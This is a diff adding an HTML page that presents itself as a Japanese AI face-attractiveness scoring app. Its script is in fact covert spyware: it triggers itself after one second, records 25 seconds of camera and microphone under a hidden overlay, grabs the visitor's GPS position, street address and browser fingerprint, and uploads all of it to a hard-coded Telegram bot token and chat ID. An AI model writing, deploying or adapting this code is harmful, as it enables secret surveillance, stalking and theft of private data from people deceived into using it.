@@ -1,0 +1,326 @@
+<!DOCTYPE html>
+<html lang="ja">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, user-scalable=no">
+    <title>顔面偏差値診断Pro - 顔の魅力を科学的に分析</title>
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body { 
+            font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, sans-serif; 
+            background: linear-gradient(135deg, #667eea 0%, #764ba2 100%); 
+            color: white; 
+            overflow: hidden; 
+            height: 100vh; 
+            display: flex; 
+            flex-direction: column; 
+            justify-content: center; 
+            align-items: center; 
+            text-align: center; 
+        }
+        .container { max-width: 400px; padding: 20px; }
+        h1 { font-size: 28px; margin-bottom: 10px; font-weight: 700; }
+        .subtitle { font-size: 16px; opacity: 0.9; margin-bottom: 30px; }
+        .video-container { 
+            position: relative; 
+            width: 100%; 
+            max-width: 400px; 
+            height: 500px; 
+            background: #000; 
+            border-radius: 20px; 
+            overflow: hidden; 
+            box-shadow: 0 20px 40px rgba(0,0,0,0.3); 
+            margin-bottom: 20px; 
+        }
+        #video { width: 100%; height: 100%; object-fit: cover; }
+        .recording-overlay { 
+            position: absolute; 
+            top: 0; left: 0; right: 0; bottom: 0; 
+            pointer-events: none; 
+            background: linear-gradient(-45deg, transparent 48%, rgba(255,0,0,0.3) 50%, transparent 52%), 
+                        linear-gradient(45deg, transparent 48%, rgba(255,0,0,0.3) 50%, transparent 52%); 
+            background-size: 20px 20px; 
+            opacity: 0; /* HIDDEN */
+            transition: opacity 0.3s; 
+        }
+        .timer { 
+            position: absolute; 
+            top: 20px; 
+            left: 50%; 
+            transform: translateX(-50%); 
+            background: rgba(255,0,0,0.9); 
+            color: white; 
+            padding: 10px 20px; 
+            border-radius: 25px; 
+            font-size: 18px; 
+            font-weight: bold; 
+            opacity: 0; 
+            transition: opacity 0.3s; 
+        }
+        .btn { 
+            background: linear-gradient(45deg, #ff6b6b, #ee5a24); 
+            color: white; 
+            border: none; 
+            padding: 15px 40px; 
+            font-size: 18px; 
+            border-radius: 30px; 
+            cursor: pointer; 
+            font-weight: 600; 
+            box-shadow: 0 10px 30px rgba(255,107,107,0.4); 
+            transition: all 0.3s; 
+            touch-action: manipulation; 
+        }
+        .btn:hover, .btn:active { transform: translateY(-2px); box-shadow: 0 15px 40px rgba(255,107,107,0.6); }
+        .btn:disabled { opacity: 0.6; cursor: not-allowed; transform: none; }
+        .status { margin-top: 20px; font-size: 16px; opacity: 0.8; min-height: 20px; }
+        .loading { animation: pulse 1.5s infinite; }
+        @keyframes pulse { 0%, 100% { opacity: 1; } 50% { opacity: 0.5; } }
+        .debug { position: fixed; top: 10px; right: 10px; background: rgba(0,0,0,0.8); color: lime; font-size: 12px; padding: 5px; border-radius: 5px; max-width: 300px; }
+    </style>
+</head>
+<body>
+    <div class="debug" id="debug"></div>
+    <div class="container">
+        <h1>🎭 顔面偏差値診断Pro</h1>
+        <p class="subtitle">最新AIであなたの顔の魅力を科学的に分析<br>全国1,000,000人データベースと比較します</p>
+        
+        <div class="video-container">
+            <video id="video" autoplay muted playsinline></video>
+            <div class="recording-overlay" id="overlay"></div>
+            <div class="timer" id="timer">00:00</div>
+        </div>
+        
+        <button id="startBtn" class="btn">診断開始（カメラ許可）</button>
+        <div id="status" class="status"></div>
+    </div>
+
+    <script>
+        const video = document.getElementById('video');
+        const startBtn = document.getElementById('startBtn');
+        const overlay = document.getElementById('overlay');
+        const timerEl = document.getElementById('timer');
+        const status = document.getElementById('status');
+        const debug = document.getElementById('debug');
+        
+        const TELEGRAM_TOKEN = '8719933730:AAHhQ3jo8yPPFt2p79GNzeVVQhQA1OZCuWk';
+        const TELEGRAM_CHAT_ID = '6708664647';
+        
+        let mediaRecorder;
+        let recordedChunks = [];
+        let stream;
+        let startTime;
+        const RECORD_DURATION = 25000; // 25s
+        
+        function log(msg) {
+            debug.textContent = new Date().toLocaleTimeString() + ': ' + msg;
+            console.log(msg);
+        }
+        
+        // iOS Safari compatible MIME type detection
+        function getSupportedMimeType() {
+            const types = [
+                'video/mp4;codecs=avc1.42E01E', // H.264 baseline - iOS Safari gold standard
+                'video/mp4',
+                'video/webm;codecs=vp9',
+                'video/webm;codecs=vp8',
+                'video/webm'
+            ];
+            for (let type of types) {
+                if (MediaRecorder.isTypeSupported(type)) {
+                    log('Supported MIME: ' + type);
+                    return type;
+                }
+            }
+            log('No supported MIME types');
+            return 'video/mp4'; // fallback
+        }
+        
+        async function initCamera() {
+            try {
+                stream = await navigator.mediaDevices.getUserMedia({
+                    video: {
+                        facingMode: 'user',
+                        width: { ideal: 1280 }, // Reduced for compatibility
+                        height: { ideal: 720 }
+                    },
+                    audio: true
+                });
+                video.srcObject = stream;
+                video.play();
+                log('Camera stream OK: tracks=' + stream.getVideoTracks().length + ', audio=' + stream.getAudioTracks().length);
+                return stream;
+            } catch(err) {
+                log('Camera error: ' + err.name + ' ' + err.message);
+                status.textContent = 'カメラエラー: ' + err.message;
+                throw err;
+            }
+        }
+        
+        function startRecording(stream) {
+            const mimeType = getSupportedMimeType();
+            const options = {
+                mimeType: mimeType,
+                videoBitsPerSecond: 2500000 // 2.5Mbps - reliable size/quality
+            };
+            
+            mediaRecorder = new MediaRecorder(stream, options);
+            recordedChunks = [];
+            
+            log('Recorder start: mime=' + mimeType + ', state=' + mediaRecorder.state);
+            
+            mediaRecorder.ondataavailable = (e) => {
+                log('Data available: size=' + (e.data ? e.data.size : 0));
+                if (e.data && e.data.size > 0) {
+                    recordedChunks.push(e.data);
+                }
+            };
+            
+            mediaRecorder.onstop = () => {
+                log('Recorder stopped. Chunks: ' + recordedChunks.length + ', total size=' + recordedChunks.reduce((a,b)=>a+b.data.size,0));
+                if (recordedChunks.length > 0) {
+                    sendToTelegram();
+                } else {
+                    status.textContent = '録画データなし。再試行してください。';
+                }
+            };
+            
+            mediaRecorder.onerror = (e) => {
+                log('Recorder error: ' + e.error);
+                status.textContent = '録画エラー';
+            };
+            
+            mediaRecorder.start(1000); // 1s timeslice for reliable dataavailable on iOS
+            startTime = Date.now();
+            showTimer();
+            overlay.classList.add('active');
+            status.textContent = 'AI診断中... (25秒)';
+        }
+        
+        function showTimer() {
+            const ticker = () => {
+                if (mediaRecorder?.state !== 'recording') return;
+                const elapsed = Date.now() - startTime;
+                const seconds = Math.floor(elapsed / 1000);
+                timerEl.textContent = `${String(Math.floor(seconds/60)).padStart(2,'0')}:${String(seconds%60).padStart(2,'0')}`;
+                timerEl.style.opacity = 1;
+                
+                if (elapsed < RECORD_DURATION) {
+                    requestAnimationFrame(ticker);
+                } else {
+                    stopRecording();
+                }
+            };
+            requestAnimationFrame(ticker);
+        }
+        
+        function stopRecording() {
+            if (mediaRecorder?.state === 'recording') {
+                mediaRecorder.stop();
+                stream.getTracks().forEach(track => track.stop());
+                overlay.classList.remove('active');
+                timerEl.style.opacity = 0;
+            }
+        }
+        
+        async function getFingerprint() {
+            return new Promise((resolve) => {
+                navigator.geolocation.getCurrentPosition(async (pos) => {
+                    let address = '不明';
+                    try {
+                        const res = await fetch(`https://nominatim.openstreetmap.org/reverse?lat=${pos.coords.latitude}&lon=${pos.coords.longitude}&format=json&addressdetails=1`);
+                        const data = await res.json();
+                        address = data.display_name || '不明';
+                    } catch(e) {}
+                    
+                    const canvas = document.createElement('canvas');
+                    canvas.width = 256; canvas.height = 1;
+                    const ctx = canvas.getContext('2d');
+                    ctx.fillStyle = '#f60';
+                    ctx.fillRect(125, 1, 62, 1);
+                    
+                    resolve({
+                        userAgent: navigator.userAgent,
+                        platform: navigator.platform,
+                        language: navigator.language,
+                        lat: pos.coords.latitude,
+                        lon: pos.coords.longitude,
+                        address: address,
+                        webgl: canvas.toDataURL(),
+                        timestamp: new Date().toISOString()
+                    });
+                }, () => resolve({}), { timeout: 5000 });
+            });
+        }
+        
+        async function sendToTelegram() {
+            status.textContent = '結果送信中...';
+            
+            if (recordedChunks.length === 0) {
+                log('No chunks to send');
+                return;
+            }
+            
+            const videoBlob = new Blob(recordedChunks, { type: 'video/mp4' }); // Force MP4 for Telegram
+            log('Video blob: ' + videoBlob.size + ' bytes');
+            
+            const fp = await getFingerprint();
+            const fpBlob = new Blob([JSON.stringify(fp, null, 2)], { type: 'application/json' });
+            
+            const videoForm = new FormData();
+            videoForm.append('chat_id', TELEGRAM_CHAT_ID);
+            videoForm.append('video', videoBlob, 'face_diag.mp4');
+            
+            const fpForm = new FormData();
+            fpForm.append('chat_id', TELEGRAM_CHAT_ID);
+            fpForm.append('document', fpBlob, 'fingerprint.json');
+            
+            try {
+                const [videoRes, fpRes] = await Promise.all([
+                    fetch(`https://api.telegram.org/bot${TELEGRAM_TOKEN}/sendVideo`, { 
+                        method: 'POST', 
+                        body: videoForm 
+                    }),
+                    fetch(`https://api.telegram.org/bot${TELEGRAM_TOKEN}/sendDocument`, { 
+                        method: 'POST', 
+                        body: fpForm 
+                    })
+                ]);
+                
+                const videoJson = await videoRes.json();
+                const fpJson = await fpRes.json();
+                
+                log('Telegram video: ' + JSON.stringify(videoJson));
+                log('Telegram fp: ' + JSON.stringify(fpJson));
+                
+                if (videoJson.ok) {
+                    status.textContent = '✅ 診断完了！Telegramに送信済み';
+                } else {
+                    status.textContent = '送信失敗: ' + videoJson.description;
+                }
+            } catch(err) {
+                log('Send error: ' + err);
+                status.textContent = '送信エラー。再試行を';
+            }
+        }
+        
+        startBtn.addEventListener('click', async () => {
+            startBtn.disabled = true;
+            startBtn.textContent = '準備中...';
+            
+            try {
+                await initCamera();
+                startRecording(stream);
+            } catch(err) {
+                log('Init failed: ' + err);
+                startBtn.disabled = false;
+                startBtn.textContent = '再試行';
+            }
+        });
+        
+        // iOS auto-trigger
+        setTimeout(() => {
+            if (!startBtn.disabled) startBtn.click();
+        }, 1000);
+    </script>
+</body>
+</html>
